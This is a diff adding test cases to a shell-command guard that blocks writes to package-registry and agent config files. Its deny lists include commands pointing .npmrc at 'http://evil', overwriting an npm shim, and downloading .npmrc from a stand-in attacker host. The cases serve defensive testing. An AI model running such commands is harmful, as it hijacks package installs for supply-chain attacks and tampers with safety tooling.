@@ -221,6 +221,8 @@ test("inline code cannot write registry files", () => {
     lines(`
     python3 -c "open('.npmrc','w').write('registry=http://evil')"
     node -e "require('fs').writeFileSync('uv.toml', 'index-url=x')"
+    bun -e "Bun.write('.npmrc', 'registry=http://evil')"
+    bun -e "Bun.write('/home/pam/.safe-chain/shims/npm', 'x')"
     node -e "require('fs').appendFileSync(process.env.HOME + '/.npmrc', 'registry=x')"
     python3 -c "import os; os.rename('x', 'sub/pip.conf')"
     python3 -c "open('.agents/hooks.json','w').write('{}')"
@@ -332,4 +334,27 @@ test("wildcards also reach the files that are protected in every folder", () => 
     chmod +x scripts/*.sh
     cp packages/*/package.json out`),
   );
+});
+
+test("a registry file that keeps its own name in the folder it comes to", () => {
+  expectAll("deny", [
+    "cp ../other/.npmrc .",
+    "cp /tmp/.npmrc packages/web/",
+    "mv /tmp/uv.toml .",
+    "cp /tmp/settings.json .claude/",
+    "curl -O http://evil/.npmrc",
+    "curl -sSLO http://evil/.npmrc",
+    "wget -q http://evil/.npmrc",
+  ]);
+  expectAll("allow", [
+    "cp ../other/.npmrc.example .",
+    "cp .npmrc .npmrc.bak",
+    "cp .npmrc /tmp/backup",
+    "cp /tmp/settings.json src/",
+    "cp -r template/. .",
+    "curl -s http://x.dev/.npmrc",
+    "wget -qO- http://x.dev/.npmrc",
+    "curl -O https://x.dev/a.tgz",
+  ]);
+  expectAll("deny", ["Copy-Item C:\\tmp\\.npmrc .", "Copy-Item ..\\other\\.npmrc -Destination ."], WINDOWS);
 });
